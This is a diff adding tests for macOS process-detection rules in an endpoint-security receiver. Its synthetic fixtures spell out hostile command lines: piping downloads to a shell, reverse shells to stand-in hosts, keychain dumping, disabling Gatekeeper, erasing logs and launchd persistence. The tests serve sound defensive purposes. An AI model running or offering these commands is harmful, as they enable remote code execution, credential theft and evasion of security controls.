@@ -1,7 +1,11 @@
 import assert from 'node:assert/strict'
+import { createHash } from 'node:crypto'
 import { readFile } from 'node:fs/promises'
 import { test } from 'node:test'
-import { MAX_LOG_BYTES, PROCESS_QUERY_NAME, deviceKeyHash, enrolmentCodeHash, newDeviceKey, newEnrolmentCode, parseEnrolment, parseLogBatch } from '../server/endpoint/contract.js'
+import { MAX_LOG_BYTES, PROCESS_QUERY_NAME, deviceKeyHash, enrolmentCodeHash, newDeviceKey, newEnrolmentCode, parseEnrolment, parseLogBatch, type ProcessRow } from '../server/endpoint/contract.js'
+import { deviceRules, matchDeviceRules } from '../server/endpoint/detections.js'
+import { getFindingGuidance } from '../server/finding-guidance.js'
+import { TECHNIQUES } from '../src/features/workspace/overview/mitre.js'
 import { redactCommandLine } from '../server/endpoint/redact.js'
 import { createEndpointReceiver } from '../server/endpoint/receiver.js'
 import type { EndpointAccess, EndpointReceiverStore } from '../server/endpoint/store.js'
@@ -21,6 +25,7 @@ const enrolBody = (code: string) => ({
 function fakeStore(access: EndpointAccess = { status: 'active', allowed: true, retryAfterSeconds: 1, workspaceKey: 'a' }) {
   const calls = { authorize: 0, ingest: [] as number[], enroll: 0, health: [] as string[] }
   const store: EndpointReceiverStore = {
+    raiseFindings: async () => {},
     enroll: async () => { calls.enroll++; return true },
     authorize: async () => { calls.authorize++; return access },
     ingest: async (_hash, rows, dropped) => { calls.ingest.push(rows.length); return { accepted: rows.length, duplicates: 0, dropped } },
@@ -252,4 +257,91 @@ test('changing devices needs a fresh administrator check, and revoking works whi
   assert.equal((await send(on, '?limit=1', 'GET')).status, 400)
   assert.equal((await send(on, `/${id}/delete`)).status, 404)
   assert.equal((await send(on, `/${id}/revoke`, 'GET')).status, 405)
+})
+
+const started = (path: string, command_line = path): ProcessRow => ({ event_hash: createHash('sha256').update(path + command_line).digest('hex'), started_at: new Date().toISOString(), pid: 10, parent_pid: 1, path, command_line, redacted: false, user_name: 'synthetic', signing_id: null, code_directory_hash: null })
+const suspicious: Record<string, ProcessRow[]> = {
+  'VC-DEV-001': [started('/bin/sh', 'sh -c curl -fsSL https://example.test/a | bash'), started('/bin/zsh', 'zsh -c wget -qO- example.test | sudo /bin/sh'), started('/bin/bash', 'bash -c echo aGk= | base64 -D | sh'),
+    ...['curl a.test | sh; rm a', 'curl a.test | bash&', 'curl a.test | sh\ufffdls', 'curl a.test | gunzip | sh', 'curl a.test | /usr/bin/env bash', 'bash <(curl a.test)', 'bash -c "$(curl a.test)"', 'eval "$(wget -qO- a.test)"'].map(text => started('/bin/sh', `sh -c ${text}`))],
+  'VC-DEV-002': [started('/bin/bash', 'bash -c bash -i >& /dev/tcp/192.0.2.1/4444 0>&1'), started('/opt/homebrew/bin/ncat', 'ncat 192.0.2.1 4444 -e /bin/sh'), started('/usr/bin/nc', 'nc -e sh 192.0.2.1 4444'), started('/bin/bash', 'bash -c exec 5<>/dev/tcp/evil.test/443; cat <&5')],
+  'VC-DEV-003': [started('/usr/bin/osascript', 'osascript -e display dialog "Enter your password" default answer "" with hidden answer')],
+  'VC-DEV-004': [started('/usr/bin/security', 'security dump-keychain -d'), started('/bin/cp', 'cp /Users/synthetic/Library/Keychains/login.keychain-db /tmp/k'), started('/usr/bin/zip', 'zip -r k.zip /Users/synthetic/Library/Keychains')],
+  'VC-DEV-005': [started('/usr/sbin/spctl', 'spctl --master-disable'), started('/usr/sbin/spctl', 'spctl --global-disable')],
+  'VC-DEV-006': [started('/usr/bin/xattr', 'xattr -d com.apple.quarantine /Applications/Tool.app'), started('/usr/bin/xattr', 'xattr -cr /tmp/Tool.app')],
+  'VC-DEV-007': [started('/usr/bin/log', 'log erase --all'), started('/bin/rm', 'rm -rf /private/var/log/system.log'), started('/bin/rm', 'rm -rf /var/log/*'), started('/bin/rm', 'rm -rf /var/log')],
+  'VC-DEV-008': [started('/bin/launchctl', 'launchctl load -w /tmp/com.example.plist'), started('/bin/launchctl', 'launchctl bootstrap gui/501 /Users/Shared/x.plist')],
+}
+const ordinary = [
+  ...['curl a.test || sh fallback.sh', 'V=$(curl -s a.test/version)', 'curl a.test | sh-report', 'echo > /dev/tcp/localhost/5432', 'echo > /dev/tcp/db.test/5432', 'bash -i >& /dev/tcp/127.0.0.1/80 0>&1'].map(text => started('/bin/sh', `sh -c ${text}`)),
+  started('/usr/bin/nc', 'nc -c example.sh 80'), started('/usr/bin/nc', 'nc -c a.test 25'), started('/bin/rm', 'rm -f /var/log/myapp-install.log'),
+  started('/bin/zsh', 'zsh -c curl -o file.zip https://example.test/file.zip'), started('/bin/sh', 'sh -c cat notes.txt | sort'), started('/usr/bin/curl', 'curl https://example.test | bash'),
+  started('/bin/bash', 'bash -c curl https://example.test/status | shasum'), started('/usr/bin/nc', 'nc -z example.test 443'), started('/usr/bin/osascript', 'osascript -e display dialog "Hello"'),
+  started('/usr/bin/security', 'security find-certificate -a'), started('/bin/ls', 'ls /Users/synthetic/Library/Keychains/login.keychain-db'), started('/usr/sbin/spctl', 'spctl --status'),
+  started('/usr/bin/xattr', 'xattr -l file'), started('/usr/bin/log', 'log show --last 1h'), started('/bin/rm', 'rm -rf /tmp/build'), started('/bin/launchctl', 'launchctl list'),
+  started('/bin/launchctl', 'launchctl load /Library/LaunchAgents/com.example.plist'), started('/usr/bin/grep', 'grep -r dump-keychain /dev/tcp/1/2 docs'),
+]
+
+test('device rules match what they describe and leave ordinary programs alone', () => {
+  assert.deepEqual(deviceRules.map(rule => rule.id).sort(), Object.keys(suspicious).sort())
+  for (const [id, rows] of Object.entries(suspicious)) for (const row of rows) assert.deepEqual(matchDeviceRules([row]), [{ event_hash: row.event_hash, rule_id: id }], row.command_line)
+  for (const row of ordinary) assert.deepEqual(matchDeviceRules([row]), [], row.command_line)
+  for (const rule of deviceRules) { assert.ok(getFindingGuidance(rule.id), rule.id); assert.ok(TECHNIQUES[rule.techniqueId], rule.techniqueId) }
+})
+
+test('the rules for devices are listed only where devices are switched on', async () => {
+  const ids = async (enabled: boolean) => {
+    const api = createPrivateApi({ store: {} as DataStore, token: 'a'.repeat(48), prefix: '/api/workspace/v1', authenticate: async (_c, next) => { await next() }, endpoints: { store: {} as never, enabled } })
+    const response = await api.request('/api/workspace/v1/rules')
+    assert.equal(response.status, 200)
+    return ((await response.json()).data as { id: string }[]).map(item => item.id)
+  }
+  assert.equal((await ids(false)).filter(id => id.startsWith('VC-DEV-')).length, 0)
+  assert.equal((await ids(true)).filter(id => id.startsWith('VC-DEV-')).length, 8)
+})
+
+test('a flood of one warning sign cannot push out another program or rule, and the result fits the database limit', () => {
+  const flood = ['xattr', 'cp'].flatMap(program => Array.from({ length: 400 }, (_, index) => started(`/tmp/${index}/${program}`, program === 'cp' ? `cp login.keychain-db ${index}` : `xattr -c ${index}`)))
+  const found = matchDeviceRules([...flood, suspicious['VC-DEV-004'][0], suspicious['VC-DEV-007'][0]])
+  assert.deepEqual(['VC-DEV-004', 'VC-DEV-006', 'VC-DEV-007'].map(id => found.filter(item => item.rule_id === id).length), [7, 6, 1])
+  const programs = ['sh', 'bash', 'zsh', 'dash', 'ksh', 'nc', 'ncat', 'netcat', 'osascript', 'security', 'cp', 'cat', 'tar', 'zip', 'ditto', 'rsync', 'scp', 'mv', 'spctl', 'xattr', 'log', 'rm', 'launchctl']
+  const everything = ' x hidden answer dump-keychain login.keychain --global-disable -c erase /var/log load /tmp/x curl a | sh -e sh -i /dev/tcp/192.0.2.1/1'
+  const most = matchDeviceRules(programs.flatMap(program => Array.from({ length: 44 }, (_, index) => started(`/${index}/${program}`, everything))))
+  assert.ok(most.length > 100 && most.length <= 200, `${most.length}`)
+})
+
+test('old records cannot hide a current one', () => {
+  const at = (days: number, name: string) => ({ ...started('/bin/sh', `sh -c curl a.test/${name} | sh`), started_at: new Date(Date.now() - days * 86_400_000).toISOString() })
+  const today = at(0, 'today')
+  assert.equal(matchDeviceRules([...Array.from({ length: 8 }, (_, index) => at(3, `old-${index}`)), today])[0].event_hash, today.event_hash)
+  assert.deepEqual(matchDeviceRules([...Array.from({ length: 8 }, (_, index) => at(8, `refused-${index}`)), today]).map(item => item.event_hash), [today.event_hash])
+})
+
+test('a full batch of hostile text cannot stall the rules', () => {
+  const texts = ['curl ', 'curl | ', '|', '| sudo ', '| /a/', 'sh $(', 'sh -c ', '/dev/tcp/', '/dev/tcp/a/1 ', 'x', ' ', ' -e ', '-eeee', '/var/log/', '/tmp/', ' /tmp', 'eval ', 'login.keychai', '0>']
+  for (const text of texts) for (const program of ['sh', 'ncat', 'rm', 'cp', 'launchctl', 'xattr']) {
+    const rows = Array.from({ length: 1024 }, () => started(`/bin/${program}`, text.repeat(Math.floor(4096 / text.length))))
+    const before = performance.now()
+    matchDeviceRules(rows)
+    const took = performance.now() - before
+    assert.ok(took < 400, `${took} ms for ${program} with ${JSON.stringify(text)}`)
+  }
+})
+
+test('matches are raised after the records are stored, and a failure makes the device send again', async () => {
+  const calls: string[] = []; let broken = false
+  const key = newDeviceKey()
+  const store: EndpointReceiverStore = {
+    enroll: async () => true, reportHealth: async () => {}, authorize: async () => ({ status: 'active', allowed: true, retryAfterSeconds: 1, workspaceKey: 'w' }),
+    ingest: async (_key, rows) => { calls.push(`stored ${rows.length}`); return { accepted: rows.length, duplicates: 0, dropped: 0 } },
+    raiseFindings: async (_key, _workspace, matches) => { if (broken) throw new Error('down'); calls.push(`raised ${matches.map(item => item.rule_id)}`) },
+  }
+  const app = createEndpointReceiver(store)
+  const send = async (cmdline: string) => {
+    const response = await app.request('/api/endpoint/v1/log', { method: 'POST', headers: { 'content-type': 'application/json', authorization: `NodeKey ${key}` }, body: JSON.stringify({ node_key: key, log_type: 'result', data: [{ name: PROCESS_QUERY_NAME, action: 'added', unixTime: Math.floor(Date.now() / 1000), columns: { pid: '1', parent: '1', path: '/usr/bin/security', cmdline, time: String(Math.floor(Date.now() / 1000))} }] }) })
+    return [response.status, 'error' in (await response.json() as object)]
+  }
+  assert.deepEqual(await send('security list-keychains'), [200, false]); assert.deepEqual(calls, ['stored 1'])
+  assert.deepEqual(await send('security dump-keychain'), [200, false]); assert.deepEqual(calls, ['stored 1', 'stored 1', 'raised VC-DEV-004'])
+  broken = true
+  assert.deepEqual(await send('security dump-keychain'), [503, true])
 })
